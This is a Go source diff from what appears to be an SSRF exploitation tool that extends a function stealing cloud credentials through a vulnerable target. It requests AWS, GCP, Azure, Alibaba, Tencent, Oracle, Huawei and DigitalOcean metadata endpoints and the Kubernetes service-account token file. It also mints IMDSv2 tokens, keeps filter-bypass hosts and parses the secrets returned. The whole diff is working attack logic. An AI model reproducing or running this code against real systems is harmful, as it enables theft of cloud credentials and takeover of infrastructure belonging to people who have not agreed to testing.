@@ -6,6 +6,7 @@ import (
 	"fmt"
 	"io"
 	"net/http"
+	"net/url"
 	"strings"
 	"time"
 )
@@ -60,17 +61,11 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 	case "aws":
 		return fetchAWSCredsVia(ctx, client, targetURL, param, spec, metaURL)
 	case "gcp":
-		tokenURL := "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
-		gcpSpec := spec
-		if gcpSpec.Headers == nil {
-			gcpSpec.Headers = map[string]string{}
+		tokenURL := deriveMetaEndpointURL(metaURL, "/computeMetadata/v1/instance/service-accounts/default/token")
+		if tokenURL == "" {
+			tokenURL = "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
 		}
-		hdrCopy := make(map[string]string, len(gcpSpec.Headers)+1)
-		for k, v := range gcpSpec.Headers {
-			hdrCopy[k] = v
-		}
-		hdrCopy["Metadata-Flavor"] = "Google"
-		gcpSpec.Headers = hdrCopy
+		gcpSpec := withBypassHeaders(spec, map[string]string{"Metadata-Flavor": "Google"})
 		_, cbody, _, _, err := doSpecProbe(ctx, client, targetURL, param, tokenURL, gcpSpec)
 		if err != nil || !strings.Contains(cbody, "access_token") {
 			// CRLF header injection fallback inside target query/URL when upstream forwards headers
@@ -92,7 +87,10 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 		}
 		return nil
 	case "alibaba":
-		ramURL := "http://100.100.100.200/latest/meta-data/ram/security-credentials/"
+		ramURL := deriveMetaEndpointURL(metaURL, "/latest/meta-data/ram/security-credentials/")
+		if ramURL == "" {
+			ramURL = "http://100.100.100.200/latest/meta-data/ram/security-credentials/"
+		}
 		_, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, ramURL, spec)
 		if err != nil {
 			return nil
@@ -108,7 +106,10 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 			}
 		}
 	case "tencent":
-		ramURL := "http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/"
+		ramURL := deriveMetaEndpointURL(metaURL, "/latest/meta-data/cam/security-credentials/")
+		if ramURL == "" {
+			ramURL = "http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/"
+		}
 		_, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, ramURL, spec)
 		if err == nil {
 			for _, role := range splitRoles(body) {
@@ -119,13 +120,34 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 			}
 		}
 	case "huawei", "oracle", "digitalocean":
-		extra := map[string]string{
-			"huawei":       "http://169.254.169.254/openstack/latest/securitykey",
-			"oracle":       "http://169.254.169.254/opc/v2/instance/",
-			"digitalocean": "http://169.254.169.254/metadata/v1.json",
+		extraPath := map[string]string{
+			"huawei":       "/openstack/latest/securitykey",
+			"oracle":       "/opc/v2/instance/",
+			"digitalocean": "/metadata/v1.json",
 		}[provider]
+		extra := deriveMetaEndpointURL(metaURL, extraPath)
+		if extra == "" {
+			extra = map[string]string{
+				"huawei":       "http://169.254.169.254/openstack/latest/securitykey",
+				"oracle":       "http://169.254.169.254/opc/v2/instance/",
+				"digitalocean": "http://169.254.169.254/metadata/v1.json",
+			}[provider]
+		}
+		pSpec := spec
+		if provider == "oracle" && headerCI(pSpec.Headers, "Authorization") == "" {
+			pSpec = withBypassHeaders(pSpec, map[string]string{"Authorization": "Bearer Oracle"})
+		}
 		if extra != "" {
-			_, cbody, _, _, err := doSpecProbe(ctx, client, targetURL, param, extra, spec)
+			_, cbody, _, _, err := doSpecProbe(ctx, client, targetURL, param, extra, pSpec)
+			if provider == "oracle" && (err != nil || !strings.Contains(cbody, "compartmentId")) {
+				v1URL := deriveMetaEndpointURL(metaURL, "/opc/v1/instance/")
+				if v1URL == "" {
+					v1URL = "http://169.254.169.254/opc/v1/instance/"
+				}
+				if _, b1, _, _, e1 := doSpecProbe(ctx, client, targetURL, param, v1URL, spec); e1 == nil && strings.Contains(b1, "compartmentId") {
+					cbody, err = b1, nil
+				}
+			}
 			if err == nil && (strings.Contains(cbody, "secret") || strings.Contains(cbody, "compartmentId") || strings.Contains(cbody, "droplet_id")) {
 				return []CloudCredentials{{Provider: provider, Fields: map[string]string{"metadata_json": cbody}}}
 			}
@@ -133,23 +155,31 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 	case "k8s":
 		saPath := "file:///var/run/secrets/kubernetes.io/serviceaccount/token"
 		_, cbody, _, _, err := doSpecProbe(ctx, client, targetURL, param, saPath, spec)
-		if err == nil && strings.Count(strings.TrimSpace(cbody), ".") == 2 && strings.HasPrefix(strings.TrimSpace(cbody), "eyJ") {
-			return []CloudCredentials{{Provider: "kubernetes", Fields: map[string]string{"sa_token": strings.TrimSpace(cbody)}}}
+		if err == nil {
+			if jwt := reK8sJWT.FindString(cbody); jwt != "" {
+				return []CloudCredentials{{Provider: "kubernetes", Fields: map[string]string{"sa_token": jwt}}}
+			}
 		}
 	case "azure":
-		azSpec := spec
-		if azSpec.Headers == nil {
-			azSpec.Headers = map[string]string{}
+		azSpec := withBypassHeaders(spec, map[string]string{"Metadata": "true"})
+		azURL := deriveMetaEndpointURL(metaURL, "/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/")
+		if azURL == "" {
+			azURL = "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
 		}
-		hdrCopy := make(map[string]string, len(azSpec.Headers)+1)
-		for k, v := range azSpec.Headers {
-			hdrCopy[k] = v
-		}
-		hdrCopy["Metadata"] = "true"
-		azSpec.Headers = hdrCopy
-		azURL := "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
 		_, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, azURL, azSpec)
-		if err == nil && (strings.Contains(body, `"access_token"`) || strings.Contains(body, `"subscriptionId"`)) {
+		hasTokenOrInst := err == nil && (strings.Contains(body, `"access_token"`) || strings.Contains(body, `"subscriptionId"`))
+		if !hasTokenOrInst {
+			instURL := deriveMetaEndpointURL(metaURL, "/metadata/instance?api-version=2021-02-01")
+			if instURL == "" {
+				instURL = "http://169.254.169.254/metadata/instance?api-version=2021-02-01"
+			}
+			if _, ibody, _, _, ierr := doSpecProbe(ctx, client, targetURL, param, instURL, azSpec); ierr == nil &&
+				(strings.Contains(ibody, `"subscriptionId"`) || strings.Contains(ibody, `"vmId"`) || strings.Contains(ibody, `"azEnvironment"`)) {
+				body = ibody
+				hasTokenOrInst = true
+			}
+		}
+		if hasTokenOrInst {
 			fields := map[string]string{"token_or_instance_json": body}
 			var azParsed struct {
 				AccessToken string `json:"access_token"`
@@ -183,7 +213,10 @@ func fetchAWSCredsVia(ctx context.Context, client *http.Client, targetURL, param
 			}
 		}
 	}
-	roleListURL := strings.TrimSuffix(metaURL, "/") + "/iam/security-credentials/"
+	roleListURL := deriveMetaEndpointURL(metaURL, "/latest/meta-data/iam/security-credentials/")
+	if roleListURL == "" {
+		roleListURL = strings.TrimSuffix(metaURL, "/") + "/iam/security-credentials/"
+	}
 	// Attempt IMDSv2 session token minting first (direct OR forwarded via SSRF when target relays method/headers)
 	hdrV2 := http.Header{}
 	var imdsV2Token string
@@ -206,21 +239,44 @@ func fetchAWSCredsVia(ctx context.Context, client *http.Client, targetURL, param
 		st, rb, _, _, rerr := doSpecProbe(ctx, client, targetURL, param, roleListURL, spec)
 		body, err = rb, rerr
 		if st == 401 || rerr != nil || strings.TrimSpace(rb) == "" {
-			// Escalate to IMDSv2 PUT token minting whenever metadata enforces v2, regardless of original sink method.
-			tokSpec := withBypassHeaders(spec, map[string]string{"X-aws-ec2-metadata-token-ttl-seconds": "21600"})
-			if strings.TrimSpace(tokSpec.Method) == "" || strings.EqualFold(tokSpec.Method, http.MethodGet) {
-				tokSpec.Method = http.MethodPut
+			// Escalate to IMDSv2 token minting while preserving the bypass URL authority and caller HTTP method.
+			imdsTokenURL := deriveMetaEndpointURL(metaURL, "/latest/api/token")
+			if imdsTokenURL == "" {
+				imdsTokenURL = "http://169.254.169.254/latest/api/token"
 			}
-			if tst, trb, _, _, terr := doSpecProbe(ctx, client, targetURL, param, "http://169.254.169.254/latest/api/token", tokSpec); terr == nil && tst == 200 && strings.TrimSpace(trb) != "" {
+			origMethod := spec.Method
+			tokSpec := withBypassHeaders(spec, map[string]string{"X-aws-ec2-metadata-token-ttl-seconds": "21600"})
+			var tst int
+			var trb string
+			var terr error
+			if strings.TrimSpace(origMethod) == "" || strings.EqualFold(origMethod, http.MethodGet) {
+				tokSpec.Method = http.MethodPut
+				tst, trb, _, _, terr = doSpecProbe(ctx, client, targetURL, param, imdsTokenURL, tokSpec)
+				if terr != nil || tst != 200 || strings.TrimSpace(trb) == "" {
+					tokSpec.Method = origMethod
+					tst, trb, _, _, terr = doSpecProbe(ctx, client, targetURL, param, imdsTokenURL, tokSpec)
+				}
+			} else {
+				// Keep non-GET endpoint methods (e.g. POST/PUT) intact first, then try PUT fallback.
+				tst, trb, _, _, terr = doSpecProbe(ctx, client, targetURL, param, imdsTokenURL, tokSpec)
+				if terr != nil || tst != 200 || strings.TrimSpace(trb) == "" {
+					tokSpec.Method = http.MethodPut
+					tst, trb, _, _, terr = doSpecProbe(ctx, client, targetURL, param, imdsTokenURL, tokSpec)
+				}
+			}
+			if terr == nil && tst == 200 && strings.TrimSpace(trb) != "" {
 				imdsV2Token = strings.TrimSpace(trb)
 				spec = withBypassHeaders(spec, map[string]string{"X-aws-ec2-metadata-token": imdsV2Token})
-				spec.Method = http.MethodGet
+				spec.Method = origMethod
 				_, body, _, _, err = doSpecProbe(ctx, client, targetURL, param, roleListURL, spec)
 			}
 		}
 		if err != nil || (!strings.Contains(body, "Credentials") && !looksLikeRoleList(body)) {
-			// Fallback to EC2 instance identity credentials endpoint
-			ec2URL := strings.TrimSuffix(metaURL, "/") + "/identity-credentials/ec2/security-credentials/ec2-instance"
+			// Fallback to EC2 instance identity credentials endpoint preserving bypass host
+			ec2URL := deriveMetaEndpointURL(metaURL, "/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance")
+			if ec2URL == "" {
+				ec2URL = strings.TrimSuffix(metaURL, "/") + "/identity-credentials/ec2/security-credentials/ec2-instance"
+			}
 			if _, eb, _, _, eerr := doSpecProbe(ctx, client, targetURL, param, ec2URL, spec); eerr == nil {
 				if cred := parseAWSCredJSON(eb); cred != nil {
 					cred.Provider = "aws_ec2_identity"
@@ -293,26 +349,66 @@ func fetchGCPToken(ctx context.Context, client *http.Client, metaURL string) []C
 	}}
 }
 
-// parseAWSCredJSON 解析 IMDS 凭据 JSON（AccessKeyId/SecretAccessKey/Token）。
+// parseAWSCredJSON 解析 IMDS 凭据 JSON（兼容 AWS AccessKeyId/SecretAccessKey/Token 与 Alibaba AccessKeySecret/SecurityToken）。
 func parseAWSCredJSON(body string) *CloudCredentials {
 	var cred struct {
 		Code            string `json:"Code"`
 		AccessKeyID     string `json:"AccessKeyId"`
 		SecretAccessKey string `json:"SecretAccessKey"`
+		AccessKeySecret string `json:"AccessKeySecret"`
 		Token           string `json:"Token"`
+		SecurityToken   string `json:"SecurityToken"`
 		Type            string `json:"Type"`
 	}
-	if json.Unmarshal([]byte(body), &cred) != nil || cred.AccessKeyID == "" || cred.SecretAccessKey == "" {
+	if json.Unmarshal([]byte(body), &cred) != nil || cred.AccessKeyID == "" {
+		return nil
+	}
+	secret := cred.SecretAccessKey
+	if secret == "" {
+		secret = cred.AccessKeySecret
+	}
+	if secret == "" {
 		return nil
 	}
 	fields := map[string]string{
 		"AccessKeyId":     cred.AccessKeyID,
-		"SecretAccessKey": cred.SecretAccessKey,
+		"SecretAccessKey": secret,
 	}
-	if cred.Token != "" {
-		fields["SessionToken"] = cred.Token
+	if cred.AccessKeySecret != "" {
+		fields["AccessKeySecret"] = cred.AccessKeySecret
+	}
+	sessTok := cred.Token
+	if sessTok == "" {
+		sessTok = cred.SecurityToken
+	}
+	if sessTok != "" {
+		fields["SessionToken"] = sessTok
 	}
 	return &CloudCredentials{Provider: "aws", Fields: fields}
+}
+
+func deriveMetaEndpointURL(metaURL, targetPathAndQuery string) string {
+	raw := strings.TrimSpace(metaURL)
+	if raw == "" || targetPathAndQuery == "" {
+		return ""
+	}
+	if i := strings.IndexByte(raw, '#'); i >= 0 {
+		raw = raw[:i]
+	}
+	u, err := url.Parse(raw)
+	if err != nil || u.Scheme == "" || u.Host == "" {
+		return ""
+	}
+	pq := targetPathAndQuery
+	if idx := strings.IndexByte(pq, '?'); idx >= 0 {
+		u.Path = pq[:idx]
+		u.RawQuery = pq[idx+1:]
+	} else {
+		u.Path = pq
+		u.RawQuery = ""
+	}
+	u.Fragment = ""
+	return u.String()
 }
 
 // looksLikeRoleList 宽松判定角色列表响应（IMDS 返回逐行角色名）。
